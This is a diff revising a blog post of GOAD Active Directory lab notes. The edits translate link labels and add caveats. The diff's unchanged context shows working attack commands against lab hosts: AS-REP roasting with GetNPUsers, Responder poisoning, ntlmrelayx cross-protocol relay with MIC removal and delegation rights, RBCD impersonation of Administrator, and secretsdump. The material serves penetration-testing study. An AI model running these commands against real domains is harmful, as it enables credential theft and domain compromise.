@@ -7,18 +7,29 @@ tags: ["GOAD", "Active Directory", "Kerberos", "Internal Security"]
 categories: ["Security Research"]
 description: "GOAD lab notes covering setup, domain reconnaissance, Kerberos, NTLM relay, and domain exploitation."
 tocOpen: true
-machineTranslated: true
 ---
 
-This article organizes my learning records in the GOAD (Game of Active Directory) lab, in the order of setting up the lab, reconnaissance scanning, finding users, enumeration within the domain, relay and utilization of existing user rights. The experiment includes multiple domain controllers and member servers. The accounts, passwords, IP addresses and operation results in this article are all from the lab.
+These notes follow my work in the GOAD (Game of Active Directory) lab: setup, reconnaissance, user and domain enumeration, relay, and the use of existing permissions. The accounts, passwords, IP addresses, and results all belong to the lab.
 
-> The notes record the experimental environment in 2023 and the tool version at that time. GOAD's installation method, tool parameters and system patch status may have changed; please combine the current instructions of [GOAD 官方项目](https://github.com/Orange-Cyberdefense/GOAD) when deploying. The MS14-068 section mainly records the principles and tool usage, and does not mean that it has been successfully used in this experimental environment.
+> These notes describe the 2023 lab and tool versions. GOAD’s deployment process, tool options, and patch status may have changed; consult the [official GOAD project](https://github.com/Orange-Cyberdefense/GOAD) before setting it up. The MS14-068 section explains the mechanism and tools; it does not record a successful exploit in this lab.
+
+## Lab approach
+
+This is a lab walkthrough rather than a single challenge. Build the environment and verify connectivity, enumerate domains, users, and services, then use any low-privilege credentials to explore Kerberos, name-resolution poisoning, NTLM relay, and domain permissions.
+
+## Key principles
+
+Each step has different prerequisites. Anonymous enumeration depends on the target configuration; AS-REP roasting and Kerberoasting depend on the account or service; NTLM relay is constrained by signing, channel binding, and protocol behavior; and delegation or vulnerability exploitation depends on permissions, versions, and patches. The commands and observed results follow, including unsuccessful attempts.
+
+## Walkthrough and verification
+
+The sections below cover setup, enumeration, relay, and the use of existing permissions in order.
 
 ## 1. Building the GOAD lab
 
 ### Successful setup
 
-It is recommended to read [GOAD 官方文档](https://github.com/Orange-Cyberdefense/GOAD) and [u21h2 的安装文章](https://qusec.cn/posts/G0AD/) first.
+It is recommended to read [official GOAD documentation](https://github.com/Orange-Cyberdefense/GOAD) and [u21h2’s installation guide](https://qusec.cn/posts/G0AD/) first.
 
 #### Installation process
 
@@ -47,7 +58,7 @@ ossyNMMMNyMMhsssssssssssssshmmmhssssssso   CPU: Intel Xeon Silver 4210 (20) @ 2.
             .-/+oossssoo+/-.
 ```
 
-Can be deployed using [deploy-goad 安装脚本](https://github.com/lkarlslund/deploy-goad.git):
+Can be deployed using [deploy-goad setup script](https://github.com/lkarlslund/deploy-goad.git):
 
 ```bash
 sudo -i
@@ -59,7 +70,7 @@ cd /opt/goad/ansible
 ansible-playbook main.yml
 ```
 
-If the installation fails, you can retry `ansible-playbook main.yml`, or execute the files one by one in order until no errors are reported.
+If provisioning fails, retry `ansible-playbook main.yml` or run the playbooks in order while investigating the errors.
 
 ```bash
  ansible-playbook build.yml        # Install stuff and prepare vm
@@ -77,7 +88,7 @@ If the installation fails, you can retry `ansible-playbook main.yml`, or execute
 
 #### Test and backup
 
-The attack machine can be built with reference to [Kali 安装记录](https://github.com/N1etzsche0/GOAD/blob/main/GOAD-Part1-Install/KALI-Install.md).
+See my [Kali setup notes](https://github.com/N1etzsche0/GOAD/blob/main/GOAD-Part1-Install/KALI-Install.md) for the attack machine.
 
 Packet loss may occur when scanning with Nmap through a SOCKS proxy.
 
@@ -100,7 +111,7 @@ arch@ctf:~$cat /etc/proxychains.conf
 socks5  127.0.0.1 1080
 ```
 
-Test using ProxyChains proxy CrackMapExec:
+Test CrackMapExec through ProxyChains:
 
 ```bash
 sudo proxychains -q poetry run crackmapexec smb  192.168.56.1/24
@@ -111,7 +122,7 @@ SMB         192.168.56.10   445    KINGSLANDING     [*] Windows 10.0 Build 17763
 SMB         192.168.56.23   445    BRAAVOS          [*] Windows Server 2016 Standard Evaluation 14393 x64 (name:BRAAVOS) (domain:essos.local) (signing:False) (SMBv1:True)
 ```
 
-backup
+Create a backup:
 
 ```bash
 ubuntu@ctf:~$vagrant snapshot save initial-setup
@@ -119,7 +130,7 @@ ubuntu@ctf:~$vagrant snapshot save initial-setup
 
 #### Troubleshooting notes
 
-When running Ansible on the server using Docker as per [官方文档](https://github.com/Orange-Cyberdefense/GOAD), the installation always stops at some stage for unknown reasons.
+When running Ansible on the server using Docker as per [official documentation](https://github.com/Orange-Cyberdefense/GOAD), the installation always stops at some stage for unknown reasons.
 
 ```bash
 sudo docker build -t goadansible .
@@ -128,7 +139,7 @@ sudo docker run -ti --rm --network host -h goadansible -v $(pwd):/goad -w /goad/
 
 I tried setting up OpenVPN on Ubuntu to access the GOAD range, but without success.
 
-If you want to deploy on Proxmox, you can refer to [GOAD 作者的文章](https://mayfly277.github.io/posts/GOAD-on-proxmox-part1-install/).
+If you want to deploy on Proxmox, you can refer to [GOAD author’s guide](https://mayfly277.github.io/posts/GOAD-on-proxmox-part1-install/).
 
 ### Failed setup
 
@@ -175,7 +186,7 @@ sudo  ansible-playbook main.yml
 
 Multiple errors occurred when running Ansible and failed after multiple attempts; this may be related to the system environment or resource configuration.
 
-Trying to rebuild using school server
+I then tried rebuilding on a school server.
 
 ## 2. Setting up a Kali attack machine (optional)
 
@@ -183,7 +194,7 @@ Trying to rebuild using school server
 
 #### Installation instructions
 
-Here refer to [Kali 官方教程](https://www.kali.org/docs/virtualization/install-vagrant-guest-vm/).
+See the [official Kali Vagrant guide](https://www.kali.org/docs/virtualization/install-vagrant-guest-vm/).
 
 ```bash
 vagrant init kalilinux/rolling
@@ -242,9 +253,11 @@ SMB         192.168.56.23   445    BRAAVOS          [*] Windows Server 2016 Stan
 SMB         192.168.56.11   445    WINTERFELL       [*] Windows 10.0 Build 17763 x64 (name:WINTERFELL) (domain:north.sevenkingdoms.local) (signing:True) (SMBv1:False)
 ```
 
-Test successful
+The test succeeded.
 
 ## 3. Reconnaissance and scanning
+
+First map hosts to domains, then use DNS and open ports to verify their roles. SMB signing status is useful when assessing relay opportunities, but it does not by itself identify a domain controller.
 
 ### Enumerate networks
 
@@ -287,7 +300,7 @@ SMB uses IP port: 139 or 445
 
 #### Find domain controllers
 
-Enumerate the DC's IPs by querying dns using nslookup
+Query DNS with `nslookup` to find the domain controllers’ IP addresses.
 
 ```bash
 nslookup -type=srv _ldap._tcp.dc._msdcs.sevenkingdoms.local 192.168.56.10
@@ -343,7 +356,7 @@ Set up the /etc/hosts file to configure DNS
 192.168.56.23   braavos.essos.local braavos
 ```
 
-Install Linux kerberos client
+Install the Linux Kerberos client:
 
 ```bash
 sudo apt install krb5-user
@@ -356,7 +369,7 @@ realm: essos.local
 servers: meereen.essos.local
 ```
 
-Configure/etc/krb5.conf
+Configure `/etc/krb5.conf`:
 
 ```bash
 [libdefaults]
@@ -434,7 +447,7 @@ drw-rw-rw-          0  Wed May 31 02:47:28 2023 Windows
 # Bye!
 ```
 
-Kerberos settings are good, cancel Ticket
+Kerberos is configured; destroy the test ticket:
 
 ```bash
 unset KRB5CCNAME
@@ -499,7 +512,7 @@ nmap -Pn -p- -sC -sV -oA full_scan_goad 192.168.56.10-12,22-23
 - Pn directly scans all provided IPs without pinging
 - p- scan all 65535 ports
 - sC executes reconnaissance script
-- sV traversal version
+- `-sV` detects service versions
 - oA outputs results in three formats (nmap classic, grep format, xml format)
 
 ```bash
@@ -924,6 +937,8 @@ Service detection performed. Please report any incorrect results at <https://nma
 
 ## 4. Find domain users
 
+Start with anonymous enumeration and username discovery, then choose password-recovery methods using the actual account policy. Password spraying can still lock accounts.
+
 ### Anonymous domain controller enumeration
 
 #### CME
@@ -1268,7 +1283,7 @@ Therefore, domain user john with RID: [0x457] Hex 0x457 equals the decimal numbe
 
 - This is the unique identifier for the john object in this domain, you will never see this paired value associated with other objects in this or any other domain
 
-Definition from [此处](https://academy.hackthebox.com/module/143/section/1269)
+Definition from [here](https://academy.hackthebox.com/module/143/section/1269)
 
 You can use the Samba rpcclient utility to interact with RPC endpoints through named pipes. Listed below are the commands that can be issued to the SAMR, LSARPC, and LSARPC-DS interfaces after establishing an SMB session (usually requiring credentials)
 
@@ -1466,13 +1481,13 @@ NORTH\jeor.mormont
 NORTH\sql_svc
 ```
 
-More[RPCClient枚举示例](https://mp.weixin.qq.com/s?__biz=Mzg4MTU4NTc2Nw==&mid=2247489122&idx=3&sn=72b43e57f58067cded2e8c4f9d463363)
+More[rpcclient enumeration examples](https://mp.weixin.qq.com/s?__biz=Mzg4MTU4NTc2Nw==&mid=2247489122&idx=3&sn=72b43e57f58067cded2e8c4f9d463363)
 
 ### Enumerate valid users with a wordlist
 
 Winterfell Domain Controller allows anonymous connections, that's why we can list domain users and groups
 
-But now this type of configuration almost never happens (instead, using a password in the user description happens x very often)
+Anonymous enumeration depends on the target configuration; passwords can also be exposed in account descriptions.
 
 Use brute force to enumerate valid users
 
@@ -1750,7 +1765,7 @@ Script krb5-enum-users summary:
 
 > A valid username will cause a TGT or error KRB5KDC_ERR_PREAUTH_REQUIRED in the AS-REP response, indicating that the user is required to perform pre-authentication
 
-When hacking a user, the badpwdcount value does not increase
+These username-enumeration requests do not submit a password. Check the environment and tool behavior separately before assuming account counters or lockout policy are unaffected.
 
 PoC using CME tools:
 
@@ -1830,7 +1845,7 @@ Know the username and get the password, two ways:
 
 > Disabling pre-authentication is a dangerous misconfiguration. An attacker can identify affected accounts, request an AS-REP from the KDC, and attempt to crack the encrypted response offline to recover the user's password.
 
-Make [字典](https://github.com/N1etzsche0/GOAD/blob/main/GOAD-Part3-Find-User/workspace/north.sevenkingdoms.local-users.txt) based on previous results
+Make [wordlist](https://github.com/N1etzsche0/GOAD/blob/main/GOAD-Part3-Find-User/workspace/north.sevenkingdoms.local-users.txt) based on previous results
 
 ```bash
 impacket-GetNPUsers north.sevenkingdoms.local/ -no-pass -usersfile north.sevenkingdoms.local-users.txt
@@ -1982,6 +1997,8 @@ Now three pairs of credentials are obtained:
 
 ## 5. User and domain environment enumeration
 
+With valid credentials, enumerate users, SPNs, shares, and ACLs. Kerberoasting obtains a service ticket for offline password guessing; it does not reveal the service account password in plaintext.
+
 ### List users
 
 - When you get an account on Active Directory, the first thing to do is always **Get a complete list of users**
@@ -2110,30 +2127,20 @@ distinguishedName: CN=maester.pycelle,OU=Crownlands,DC=sevenkingdoms,DC=local
 
 #### Kerberos protocol
 
-[Kerberos协议概述](https://y4er.com/posts/kerberos-as_req-and-as_rep/):
-> Kerberos is a network authentication protocol proposed by MIT (Massachusetts Institute of Technology)
+Kerberos has three main roles: the client, the server providing a service, and the Key Distribution Center (KDC), which issues tickets. In Active Directory, domain controllers run the KDC. A ticket supports authentication; the service still applies its authorization information and access-control policy to the requested resource.
 
-> It is designed to provide strong authentication for client/server applications by using key encryption technology
+See also the [Kerberos overview](https://y4er.com/posts/kerberos-as_req-and-as_rep/).
 
-> There are three main roles in the Kerberos protocol:
-
->
-> 1. Client who accesses the service (hereinafter referred to as Client or user)
-> 2. Server that provides services (hereinafter referred to as services)
-> 3. Introduction to KDC (Key Distribution Center) kerberos testing tools
-
-> The KDC service will be installed in the domain controller of a domain by default, and the Client and Server are users or services in the domain, such as HTTP services and SQL services. Whether the Client has permission to access server-side services in Kerberos is determined by the ticket issued by the KDC.
-
-The simplified authentication process of kerberos is as shown below
+Here is a simplified exchange; see Microsoft’s descriptions of the [AS exchange](https://learn.microsoft.com/en-us/windows/win32/secauthn/authentication-service-exchange) and [TGS exchange](https://learn.microsoft.com/en-us/windows/win32/secauthn/ticket-granting-service-exchange):
 
 ![kerberos](part4-kerberos.png)
 
-1. AS_REQ: Client initiates AS_REQ to KDC, and the request credential is the timestamp encrypted by Client hash.
-2. AS_REP: KDC uses Client hash to decrypt. If the result is correct, it returns a TGT ticket encrypted with krbtgt hash. TGT contains PAC, and PAC contains Client's sid and the group to which the Client belongs.
-3. TGS_REQ: Client uses TGT ticket to initiate TGS_REQ request for specific services to KDC.
-4. TGS_REP: KDC uses krbtgt hash to decrypt. If the result is correct, it returns the TGS ticket encrypted with the service hash (this step does not matter whether the user has permission to access the service, as long as the TGT is correct, the TGS ticket will be returned)
-5. AP_REQ: Client holds TGS ticket to request service
-6. AP_REP: The service uses its own hash to decrypt the TGS ticket. If the decryption is correct, it takes the PAC to the KDC and asks if the client has access rights. The domain controller decrypts the PAC to obtain the client's sid and group, and then determines whether the client has the right to access the service based on the ACL of the service.
+1. **AS-REQ:** The client requests a TGT from the KDC. A common preauthentication method encrypts a timestamp with a key derived from the user’s password.
+2. **AS-REP:** After validating the request, the KDC returns a TGT and session-key material. The KDC protects the TGT with its own key; the client decrypts its copy of the session key with the client key.
+3. **TGS-REQ:** The client presents the TGT and an authenticator to request a ticket for a particular service.
+4. **TGS-REP:** The KDC validates the request and returns a service ticket and session-key material. The ticket is protected with the service account’s key.
+5. **AP-REQ:** The client presents the service ticket and authenticator to the service, which validates them and applies its authorization policy.
+6. **AP-REP:** When mutual authentication is requested, the service returns a response protected with the session key for the client to verify.
 
 #### Introduction to SPN
 
@@ -2157,20 +2164,13 @@ serviceclass/host:port/servicename
 2. Host has two forms, FQDN and NetBIOS name, such as server01.test.com and server01
 3. If the service is running on the default port, the port number (port) can be omitted
 
-**kerberoasting:**
-> Discover services (such as MSSQL) through SPN
->
-> Have ordinary user rights in the domain
->
-> Interact with the SPN service and request a Kerberos ticket (when the user's TGT is verified as valid, the TGS will send a ticket to the user, which uses the same NTLM Hash as the computer service account of the SPN associated service, such as the hash of the MSSQL account)
->
-> Use a password wordlist to attempt offline cracking of the Kerberos service ticket.
->
-> If successful, the password of the MSSQL service account is obtained
->
-> An attacker can forge a TGS silver ticket and identify the access account as a domain administrator account in TGS to obtain domain administrator access to the service.
->
-> Or used for delegation attacks (most service accounts will be set up for delegation. If it is unconstrained delegation, after obtaining the password of the service account, you can directly obtain domain administrator permissions)
+**Kerberoasting:**
+
+1. Use valid domain credentials to enumerate SPNs and request service tickets from the KDC.
+2. Attempt to crack the encrypted part of a service ticket offline using password candidates. The encryption type may be RC4 or AES, depending on the account and environment.
+3. A successful guess recovers the service account’s password. Access to services and possible delegation attacks still depend on the account’s permissions, configuration, and other conditions; domain administrator access does not follow automatically.
+
+Under the right conditions, a service account key can also be used to forge a Silver Ticket for that service. Its effective authorization remains subject to the target service and environment.
 
 - In Active Directory, we often see users with SPNs set up
 
@@ -2228,7 +2228,7 @@ Get another user account password
 
 ### Share enumeration
 
-Using the previous attempt to get the account and password, there is a new shared folder that is readable (there is nothing in the range, but you may often get interesting information in a real penetration)
+The recovered credentials allow us to read another share. It contains nothing useful in this lab, though shares can contain useful information in other environments.
 
 ```bash
 crackmapexec smb 192.168.56.10-23 -u jon.snow -p iknownothing -d north.sevenkingdoms.local --shares
@@ -2468,7 +2468,7 @@ SMB         192.168.56.10   445    KINGSLANDING     SYSVOL          READ        
 
 ### DNS dump
 
-[Active Directory 集成 DNS 转储工具](https://github.com/dirkjanm/adidnsdump)
+[Active Directory-integrated DNS dump tool](https://github.com/dirkjanm/adidnsdump)
 > By default, any user in Active Directory can enumerate all DNS records in a domain or forest DNS zone. Similar to zone transfer, this tool enables the enumeration and export of all DNS records in a zone for reconnaissance purposes on internal networks.
 
 ```bash
@@ -2498,7 +2498,7 @@ A,@,192.168.56.11
 
 ### Bloodhound
 
-- Boodhound is one of the best tools for Active Directory penetration testing. This tool will help you find all paths to crack AD. It is a must-have tool in your arsenal!
+- BloodHound helps visualize Active Directory relationships and potential attack paths.
 - To start bloodhound you first need to retrieve all data from different domains
 
 Linux environment, use python script directly:
@@ -2617,7 +2617,7 @@ Traceback (most recent call last):
 impacket.krb5.kerberosv5.KerberosError: Kerberos SessionError: KRB_AP_ERR_BAD_INTEGRITY(Integrity check on decrypted field failed)
 ```
 
-So add parameter --auth-method ntml
+Force NTLM with `--auth-method ntlm`:
 
 - --auth-method {auto,ntlm,kerberos} Authentication method. Force the use of Kerberos or NTLM, or use automatic mode to use NTLM if Kerberos fails
 
@@ -2799,6 +2799,8 @@ bloodhound-python --zip -c All -d north.sevenkingdoms.local -u brandon.stark -p 
 
 ## 6. Name resolution poisoning and NTLM relay
 
+This section distinguishes capturing authentication responses for possible offline guessing from relaying an authentication attempt to another service. Relay feasibility depends on the target protocol and its protections.
+
 ### Responder
 
 You can use [Responder](https://github.com/lgandx/Responder) to obtain the following information:
@@ -2808,9 +2810,9 @@ You can use [Responder](https://github.com/lgandx/Responder) to obtain the follo
 - Ability to redirect authentication (NTLM relay)
 - .....
 
-In the lab, there are two bots to simulate LLMRN, MDNS and NBT-NS requests, one user has a weak password but does not have admin rights, and the other user has admin rights but uses a strong password
+Two lab bots simulate LLMNR, mDNS, and NBT-NS requests: one account has a weak password but no admin rights; the other is an administrator with a stronger password.
 
-StartResponder
+Start Responder:
 
 ```bash
 sudo responder -I eth1
@@ -3444,7 +3446,7 @@ You can see that the http request of the machine account ESSOS/BRAAVOS$ is forwa
 [*] fake01$ can now impersonate users on BRAAVOS$ via S4U2Proxy
 ```
 
-Next, we carry out a **resource-based constrained delegation attack**, use getST to call S4U2Self and S4U2Proxy, and complete the attack on the server Braavos$
+Next, use **resource-based constrained delegation** and `getST` to request tickets through S4U2Self and S4U2Proxy for `BRAAVOS$`.
 
 ```bash
 impacket-getST -spn cifs/braavos.essos.local essos.local/fake01\$ -impersonate Administrator
@@ -3506,7 +3508,7 @@ To perform forced operations instead of choosing from multiple methods, you can 
 
 According to [hackndo](https://en.hackndo.com/ntlm-relay/) and [The Hacker Recipes](https://www.thehacker.recipes/ad/movement/ntlm/relay), SMBv2 cannot be relayed across protocols to LDAP(S) unless the target is affected by CVE-2019-1040.
 
-Start ntlmrelayx, remove mic, relay across protocols to ldpas, create new computer account and grant it delegated rights to victim machine
+Start ntlmrelayx with MIC removal and attempt cross-protocol relay to LDAPS, creating a computer account and granting it delegation rights over the target.
 
 ```bash
 impacket-ntlmrelayx -t ldaps://meereen.essos.local -smb2support --remove-mic --add-computer fake03 --delegate-access
@@ -3524,7 +3526,7 @@ Although ntlmrelayx reports an error, Coercer can see that the fake03 computer w
 
 ![Coerced+ntlmrelayx](part5-coerced-ntlmrelayx.png)
 
-Then follow the previous attack on RBCD (Resource Constrained Delegation) to upgrade to the administrator privileges of the braavos machine.
+Then use the previous RBCD (resource-based constrained delegation) approach to obtain access as an administrator on Braavos.
 
 ```bash
 impacket-getST -spn HOST/BRAAVOS.ESSOS.LOCAL -impersonate Administrator -dc-ip 192.168.56.12 'ESSOS.LOCAL/fake03$:7>nbN{V(V_,M/rv'
@@ -3634,6 +3636,8 @@ Reference links:
 <https://www.thehacker.recipes/ad/movement/ntlm/relay>
 
 ## 7. Using existing domain user permissions
+
+Finally, examine several paths starting with existing domain-user permissions. Each requires its own permission and patch checks; the MS14-068 notes cover the mechanism and tools, not a successful exploit in this lab.
 
 ### MS14-068
 
@@ -3931,7 +3935,7 @@ TGS_REQ:
 [*] Saving ticket in administrator@CIFS_winterfell.north.sevenkingdoms.local@NORTH.SEVENKINGDOMS.LOCAL.ccache
 ```
 
-- Provide ST for DCSync (Volume Shadow Copy Service reads ntds.dit)
+- Run `secretsdump` with the service ticket. This output uses DRSUAPI to retrieve domain data; DCSync uses directory replication and is distinct from reading `ntds.dit` through a volume shadow copy.
 
 ```bash
 export KRB5CCNAME=administrator@CIFS_winterfell.north.sevenkingdoms.local@NORTH.SEVENKINGDOMS.LOCAL.ccache
@@ -4052,7 +4056,7 @@ SEVENKINGDOMS$:des-cbc-md5:92d5bf79fe57158a
 
 ##### Print Spooler
 
-Print Spooler is Microsoft's built-in service for managing print jobs. It is enabled by default and runs in the SYSTEM context.
+Print Spooler is the Windows service for managing print jobs. When enabled, it runs in the SYSTEM context.
 
 The printer spooler registers 3 RPC protocols:
 
@@ -4594,6 +4598,6 @@ SEVENKINGDOMS$:des-cbc-md5:92d5bf79fe57158a
 
 ## References
 
-- [GOAD 实验笔记仓库](https://github.com/N1etzsche0/GOAD)
-- [GOAD 官方项目](https://github.com/Orange-Cyberdefense/GOAD)
-- [GOAD 搭建参考](https://www.qusec.cn/posts/G0AD/) and [GOAD 学习参考](https://www.qusec.cn/posts/GOAD/)
+- [GOAD lab notes repository](https://github.com/N1etzsche0/GOAD)
+- [official GOAD project](https://github.com/Orange-Cyberdefense/GOAD)
+- [GOAD setup guide](https://www.qusec.cn/posts/G0AD/) and [GOAD study notes](https://www.qusec.cn/posts/GOAD/)
